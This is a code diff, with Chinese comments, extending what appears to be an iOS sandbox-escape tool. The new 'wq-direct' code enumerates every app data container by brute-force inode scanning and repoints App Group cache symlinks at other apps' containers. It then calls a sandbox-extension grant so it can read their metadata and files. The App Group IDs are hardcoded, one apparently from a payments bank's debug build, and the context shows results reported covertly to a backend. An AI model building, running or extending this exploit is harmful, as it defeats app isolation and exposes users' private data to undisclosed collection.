@@ -2323,3 +2323,233 @@ int sandbox_bridge_run(void)
     // 结果编码成整数，交给 Swift 用 ping 上报后台（probe.log 里的行看不到）
     return grants * 1000 + apps;
 }
+
+// ===========================================================================
+//  Step135 — wq-direct：不依赖 MHA 身份的容器发现与读取
+//
+//  参考包（同类工具）实测成立的替代路径：
+//      [wq] bootstrap ready grants=277 apps=273
+//      [wq] symlink ok <AppGroup>/Library/Caches -> <container>
+//  做法：fsgetpath + statfs(fsid) 扫 inode 列出 Data/Application 下所有容器，
+//  对每个路径先把 AppGroup 的 Library/Caches 软链到目标路径，再调
+//  worse_query_grant_path()（= sbx_wq_grant），之后直接按路径读 metadata / 文件。
+//  全程不碰 MCM，所以不需要 com.apple.mobile.MobileHouseArrest 这个 bundle id。
+// ===========================================================================
+
+#include <errno.h>
+
+static NSArray<NSString *> *wq_direct_group_ids(void)
+{
+    // entitlements 里声明的组优先，其余是签名证书里读出来的历史组。
+    return @[
+        @"group.com.airtelpaymentsbank.uat.debug.GrowthPN",
+        @"group.com.ngyl.trx",
+        @"group.3ea9199fd34d0f2d.1",
+        @"group.3ea9199fd34d0f2d.2",
+        @"group.3ea9199fd34d0f2d.3",
+        @"group.3ea9199fd34d0f2d.4",
+        @"group.3ea9199fd34d0f2d.5",
+    ];
+}
+
+// 软链槽位：<AppGroup>/Library/Caches，兜底自己 Documents 下的 .wqdirect/Library/Caches。
+static NSArray<NSString *> *wq_direct_slots(void)
+{
+    static NSArray<NSString *> *slots = nil;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        NSMutableArray<NSString *> *out = [NSMutableArray array];
+        NSFileManager *fm = [NSFileManager defaultManager];
+        for (NSString *gid in wq_direct_group_ids()) {
+            NSURL *u = [fm containerURLForSecurityApplicationGroupIdentifier:gid];
+            if (!u) { sbx_log(@"wq-direct: slot group miss %@", gid); continue; }
+            NSString *lib = [u.path stringByAppendingPathComponent:@"Library"];
+            [fm createDirectoryAtPath:lib withIntermediateDirectories:YES attributes:nil error:NULL];
+            // isWritableFileAtPath 对 App Group 会假阴性，真写一个探针文件才可信。
+            NSString *probe = [lib stringByAppendingPathComponent:@".wqdirect_probe"];
+            int fd = open(probe.fileSystemRepresentation, O_WRONLY | O_CREAT, 0644);
+            if (fd < 0) {
+                sbx_log(@"wq-direct: slot not writable %@ errno=%d", lib, errno);
+                continue;
+            }
+            close(fd);
+            unlink(probe.fileSystemRepresentation);
+            NSString *slot = [lib stringByAppendingPathComponent:@"Caches"];
+            [out addObject:slot];
+            sbx_log(@"wq-direct: slot ok %@", slot);
+        }
+        NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+        if (docs.length) {
+            NSString *lib = [docs stringByAppendingPathComponent:@".wqdirect/Library"];
+            [fm createDirectoryAtPath:lib withIntermediateDirectories:YES attributes:nil error:NULL];
+            [out addObject:[lib stringByAppendingPathComponent:@"Caches"]];
+        }
+        slots = out;
+        sbx_log(@"wq-direct: slots=%d", (int)out.count);
+    });
+    return slots;
+}
+
+int wq_direct_slot_count(void)
+{
+    return (int)wq_direct_slots().count;
+}
+
+NSString *wq_direct_slot_path(int index)
+{
+    NSArray<NSString *> *s = wq_direct_slots();
+    if (index < 0 || (NSUInteger)index >= s.count) return nil;
+    return s[(NSUInteger)index];
+}
+
+// 把 <AppGroup>/Library/Caches 软链到 target —— 参考包日志里每条 grant 前都有
+// 一行 "symlink ok"，不先改软链，签发的扩展不覆盖新路径（Step81 实测 errno=1 EPERM）。
+int wq_direct_link_slot(NSString *target)
+{
+    if (target.length == 0) return -1;
+    static NSLock *lock = nil;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ lock = [NSLock new]; });
+
+    [lock lock];
+    int result = -1;
+    @try {
+        NSArray<NSString *> *slots = wq_direct_slots();
+        int lastErrno = -1;
+        for (NSString *slot in slots) {
+            unlink(slot.fileSystemRepresentation);   // 只删链接本身，不删目标
+            if (symlink(target.fileSystemRepresentation, slot.fileSystemRepresentation) != 0) {
+                lastErrno = errno;
+                continue;
+            }
+            sbx_log(@"wq-direct: symlink ok slot=%@ -> %@", slot, target);
+            result = 0;
+            break;
+        }
+        if (result != 0) {
+            sbx_log(@"wq-direct: symlink FAIL target=%@ errno=%d", target, lastErrno);
+            result = lastErrno;
+        }
+    } @finally {
+        [lock unlock];
+    }
+    return result;
+}
+
+// fsgetpath + statfs 的 fsid 扫 inode，枚举 root 下的容器目录。
+NSString *wq_direct_scan_containers(NSString *root, NSString *component, int maxContainers,
+                                    int *outScanned, int *outFound)
+{
+    if (root.length == 0) root = @"/private/var/mobile/Containers/Data/Application";
+    if (component.length == 0) component = @"Application";
+    if (maxContainers <= 0) maxContainers = 512;
+    if (outScanned) *outScanned = 0;
+    if (outFound) *outFound = 0;
+
+    struct statfs sfs;
+    memset(&sfs, 0, sizeof(sfs));
+    if (statfs(root.fileSystemRepresentation, &sfs) != 0) {
+        sbx_log(@"wq-direct: inode-scan path statfs FAIL root=%@ errno=%d", root, errno);
+        return nil;
+    }
+    fsid_t fsid = sfs.f_fsid;
+    sbx_log(@"wq-direct: inode-scan path start root=%@ fsid=%d/%d", root, fsid.val[0], fsid.val[1]);
+
+    // /var 与 /private/var 是两条不同的沙盒路径，两种前缀都要认。
+    NSString *rootPriv = [root hasPrefix:@"/private/"] ? root : [@"/private" stringByAppendingString:root];
+    NSString *rootBare = [root hasPrefix:@"/private"]
+        ? [root substringFromIndex:@"/private".length]
+        : root;
+
+    NSMutableArray<NSString *> *paths = [NSMutableArray array];
+    NSMutableSet<NSString *> *seen = [NSMutableSet set];
+    NSString *marker = [NSString stringWithFormat:@"/%@/", component];
+    const char *markerC = marker.UTF8String;
+    char buf[MAXPATHLEN];
+    int scanned = 0, found = 0;
+
+    for (uint64_t ino = 1; ino < 0x800000ULL; ino++) {
+        ssize_t n = fsgetpath(buf, sizeof(buf), &fsid, ino);
+        if (n <= 0) continue;
+        scanned++;
+        if (!strstr(buf, markerC)) continue;
+        NSString *p = [NSString stringWithUTF8String:buf];
+        if (!p) continue;
+        // 必须真在 root 下（排除 /var/containers/Bundle/Application/... 这类同名层级）
+        if (![p hasPrefix:rootPriv] && ![p hasPrefix:rootBare]) continue;
+        NSArray<NSString *> *comp = [p pathComponents];
+        NSUInteger idx = [comp indexOfObject:component];
+        if (idx == NSNotFound || idx + 2 >= comp.count) continue;   // 只要 UUID 下面还有东西
+        NSString *uuid = comp[idx + 1];
+        if (uuid.length < 30) continue;
+        NSString *prefix = [p hasPrefix:@"/private/"] ? rootPriv : rootBare;
+        NSString *rp = [prefix stringByAppendingPathComponent:uuid];
+        if ([seen containsObject:rp]) continue;
+        [seen addObject:rp];
+        [paths addObject:rp];
+        found++;
+        if (found >= maxContainers) break;
+    }
+
+    if (outScanned) *outScanned = scanned;
+    if (outFound) *outFound = found;
+    sbx_log(@"wq-direct: inode-scan path done root=%@ containers=%d inodes=%d",
+            root, found, scanned);
+    return [paths componentsJoinedByString:@"\n"];
+}
+
+static NSString *g_wqLastMetaPath = nil;
+static int g_wqMetaFailLogged = 0;
+
+NSString *wq_direct_last_metadata_path(void)
+{
+    return g_wqLastMetaPath;
+}
+
+// 读 .com.apple.mobile_container_manager.metadata.plist，返回 MCMMetadataIdentifier。
+// 两种前缀都试，失败时把 errno + 实际路径写进日志（grantScan 里 identified=0 的排查点）。
+NSString *wq_direct_read_metadata_id(NSString *containerPath, int *outErrno)
+{
+    if (containerPath.length == 0) {
+        if (outErrno) *outErrno = EINVAL;
+        return nil;
+    }
+    NSString *metaName = @".com.apple.mobile_container_manager.metadata.plist";
+    NSString *alt = [containerPath hasPrefix:@"/private/"]
+        ? [containerPath substringFromIndex:@"/private".length]
+        : [@"/private" stringByAppendingString:containerPath];
+    NSArray<NSString *> *candidates = @[containerPath, alt];
+
+    int lastErrno = 0;
+    for (NSString *base in candidates) {
+        if (base.length == 0) continue;
+        NSString *mp = [base stringByAppendingPathComponent:metaName];
+        int fd = open(mp.fileSystemRepresentation, O_RDONLY);
+        if (fd < 0) {
+            lastErrno = errno;
+            g_wqLastMetaPath = mp;
+            if (g_wqMetaFailLogged < 6) {
+                sbx_log(@"wq-direct: metadata FAIL path=%@ errno=%d (%s)", mp, errno, strerror(errno));
+                g_wqMetaFailLogged++;
+            }
+            continue;
+        }
+        NSMutableData *md = [NSMutableData data];
+        char tmp[4096];
+        ssize_t rd;
+        while ((rd = read(fd, tmp, sizeof(tmp))) > 0) [md appendBytes:tmp length:(NSUInteger)rd];
+        close(fd);
+        if (md.length == 0) { lastErrno = EIO; continue; }
+        NSDictionary *pl = [NSPropertyListSerialization propertyListWithData:md
+                               options:NSPropertyListImmutable format:NULL error:NULL];
+        if (![pl isKindOfClass:[NSDictionary class]]) { lastErrno = EINVAL; continue; }
+        id bid = pl[@"MCMMetadataIdentifier"];
+        if (![bid isKindOfClass:[NSString class]] || [bid length] == 0) { lastErrno = ENOENT; continue; }
+        g_wqLastMetaPath = mp;
+        if (outErrno) *outErrno = 0;
+        return (NSString *)bid;
+    }
+    if (outErrno) *outErrno = lastErrno;
+    return nil;
+}
+
